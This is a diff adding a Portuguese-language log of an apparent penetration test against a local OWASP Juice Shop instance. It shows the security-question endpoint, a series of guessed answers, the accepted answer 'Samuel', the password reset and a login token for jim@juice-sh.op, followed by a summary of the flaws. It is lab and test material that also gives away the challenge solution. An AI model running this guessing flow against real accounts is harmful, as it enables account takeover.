@@ -1,0 +1,28 @@
+================================================================================
+TESTE DE VERIFICAÇÃO DEFENSIVA — PTES (Fluxo Completo de Recuperação de Senha: Jim)
+Alvo: http://localhost:3000 | Conta-alvo: jim@juice-sh.op
+================================================================================
+
+--- Etapa 1: Obtenção da Pergunta de Segurança da Conta ---
+  Rota de consulta : GET http://localhost:3000/rest/user/security-question?email=jim@juice-sh.op
+  Pergunta obtida  : 'Your eldest siblings middle name?'
+
+--- Etapa 2: Submissão de Respostas Plausíveis e Tentativa de Redefinição ---
+  [01/7] resposta='James'    | HTTP 401 | 0.028s -> Rejeitada (Wrong answer to security question.)
+  [02/7] resposta='John'     | HTTP 401 | 0.030s -> Rejeitada (Wrong answer to security question.)
+  [03/7] resposta='George'   | HTTP 401 | 0.025s -> Rejeitada (Wrong answer to security question.)
+  [04/7] resposta='Sam'      | HTTP 401 | 0.024s -> Rejeitada (Wrong answer to security question.)
+  [05/7] resposta='Samuel'   | HTTP 200 | 0.038s -> ACEITA! Senha redefinida com sucesso.
+
+--- Etapa 3: Verificação de Comprometimento da Conta (/rest/user/login) ---
+  Login como jim@juice-sh.op com a nova senha -> HTTP 200 | TOKEN EMITIDO (Conta comprometida!)
+
+================================================================================
+RELATÓRIO FINAL PTES (Reset Jim's Password)
+================================================================================
+Conta-alvo                 : jim@juice-sh.op
+Pergunta de segurança      : 'Your eldest siblings middle name?'
+Resposta aceita pela API   : 'Samuel'
+Conta comprometida         : SIM (Vulnerável)
+CONCLUSÃO: A combinação de exposição não autenticada da pergunta de segurança, pergunta baseada em informação pública/OSINT ('Samuel') e ausência de bloqueio de tentativas permitiu a tomada completa da conta jim@juice-sh.op.
+================================================================================
